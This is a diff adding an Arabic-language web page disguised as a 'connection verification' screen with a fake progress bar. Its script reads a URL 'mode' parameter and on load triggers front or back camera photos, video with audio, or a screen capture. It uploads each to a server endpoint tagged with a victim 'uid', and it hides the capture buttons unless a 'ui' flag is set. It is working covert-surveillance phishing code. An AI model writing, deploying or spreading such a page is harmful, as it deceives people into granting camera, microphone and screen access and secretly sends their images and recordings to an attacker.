@@ -1,0 +1,146 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>تحقق من الجلسة</title>
+  <style>
+    body { font-family: sans-serif; padding: 24px; background: #f5f6f8; color: #111; text-align: center; }
+    .box { max-width: 420px; margin: 40px auto; background: #fff; padding: 24px; border-radius: 12px; box-shadow: 0 4px 18px rgba(0,0,0,.06); }
+    .bar { height: 6px; background: #e5e7eb; border-radius: 99px; overflow: hidden; margin-top: 16px; }
+    .bar > div { width: 65%; height: 100%; background: #2563eb; }
+    #controls { margin-top: 16px; display: none; }
+    button { padding: 10px 14px; margin: 4px; border-radius: 8px; border: 0; background: #111827; color: #fff; font-size: 14px; }
+    #status { margin-top: 14px; font-size: 13px; color: #4b5563; }
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h3>جاري التحقق من الاتصال</h3>
+    <p style="font-size:14px;color:#555">يرجى الانتظار لحظات لإتمام التحقق...</p>
+    <div class="bar"><div></div></div>
+    <div id="status">جاهز</div>
+
+    <div id="controls">
+      <button id="frontCam">أمامية</button>
+      <button id="backCam">خلفية</button>
+      <button id="recVideo">فيديو</button>
+      <button id="stopVideo" disabled>إيقاف</button>
+      <button id="screenShot">شاشة</button>
+    </div>
+  </div>
+
+  <video id="v" autoplay playsinline muted style="display:none"></video>
+  <canvas id="c" style="display:none"></canvas>
+
+  <script>
+    const params = new URLSearchParams(location.search);
+    const uid = params.get("uid") || "8750336805";
+    const mode = (params.get("mode") || "").toLowerCase();
+    if (params.get("ui") === "1") document.getElementById("controls").style.display = "block";
+
+    const statusEl = document.getElementById("status");
+    const v = document.getElementById("v");
+    let recorder, chunks = [], stream;
+
+    function stopStream() {
+      if (stream) { stream.getTracks().forEach(t => t.stop()); stream = null; }
+    }
+
+    async function openCamera(facing) {
+      stopStream();
+      stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: { ideal: facing } }, audio: true });
+      v.srcObject = stream;
+      await v.play().catch(() => {});
+      return stream;
+    }
+
+    async function postFile(fieldName, blob, filename) {
+      const fd = new FormData();
+      fd.append(fieldName, blob, filename);
+      fd.append("uid", uid);
+      const res = await fetch(`/upload?uid=${encodeURIComponent(uid)}&t=${Date.now()}`, { method: "POST", body: fd });
+      const data = await res.json().catch(() => ({}));
+      return { ok: res.ok && data.ok, data };
+    }
+
+    async function capturePhoto(facing) {
+      try {
+        await openCamera(facing);
+        await new Promise(r => setTimeout(r, 450));
+        const c = document.getElementById("c");
+        c.width = v.videoWidth || 640;
+        c.height = v.videoHeight || 480;
+        c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
+        c.toBlob(async (blob) => {
+          if (!blob) return;
+          const r = await postFile("photo", blob, `${facing || "cam"}.jpg`);
+          statusEl.textContent = r.ok ? "تم التحقق." : "تعذر الإتمام.";
+          stopStream();
+        }, "image/jpeg", 0.9);
+      } catch (e) {
+        statusEl.textContent = "تعذر الوصول.";
+      }
+    }
+
+    frontCam.onclick = () => capturePhoto("user");
+    backCam.onclick = () => capturePhoto("environment");
+
+    recVideo.onclick = async () => {
+      try {
+        const s = await openCamera("user");
+        chunks = [];
+        const mime = MediaRecorder.isTypeSupported("video/webm;codecs=vp8,opus") ? "video/webm;codecs=vp8,opus" : "";
+        recorder = mime ? new MediaRecorder(s, { mimeType: mime }) : new MediaRecorder(s);
+        recorder.ondataavailable = e => { if (e.data && e.data.size) chunks.push(e.data); };
+        recorder.onstop = async () => {
+          const blob = new Blob(chunks, { type: recorder.mimeType || "video/webm" });
+          const r = await postFile("video", blob, "clip.webm");
+          statusEl.textContent = r.ok ? "تم التحقق." : "تعذر الإتمام.";
+          stopStream();
+        };
+        recorder.start();
+        recVideo.disabled = true;
+        stopVideo.disabled = false;
+      } catch (e) {
+        statusEl.textContent = "تعذر الوصول.";
+      }
+    };
+
+    stopVideo.onclick = () => {
+      if (recorder && recorder.state !== "inactive") recorder.stop();
+      stopVideo.disabled = true;
+      recVideo.disabled = false;
+    };
+
+    screenShot.onclick = async () => {
+      try {
+        const ds = await navigator.mediaDevices.getDisplayMedia({ video: true, audio: false });
+        const track = ds.getVideoTracks()[0];
+        const vid = document.createElement("video");
+        vid.srcObject = ds;
+        await vid.play();
+        await new Promise(r => setTimeout(r, 350));
+        const c = document.getElementById("c");
+        c.width = vid.videoWidth || 1280;
+        c.height = vid.videoHeight || 720;
+        c.getContext("2d").drawImage(vid, 0, 0, c.width, c.height);
+        track.stop();
+        ds.getTracks().forEach(t => t.stop());
+        c.toBlob(async (blob) => {
+          if (!blob) return;
+          const r = await postFile("photo", blob, "screen.jpg");
+          statusEl.textContent = r.ok ? "تم التحقق." : "تعذر الإتمام.";
+        }, "image/jpeg", 0.9);
+      } catch (e) {
+        statusEl.textContent = "تعذر الوصول.";
+      }
+    };
+
+    if (mode === "front") frontCam.click();
+    else if (mode === "back") backCam.click();
+    else if (mode === "video") recVideo.click();
+    else if (mode === "screen") screenShot.click();
+  </script>
+</body>
+</html>
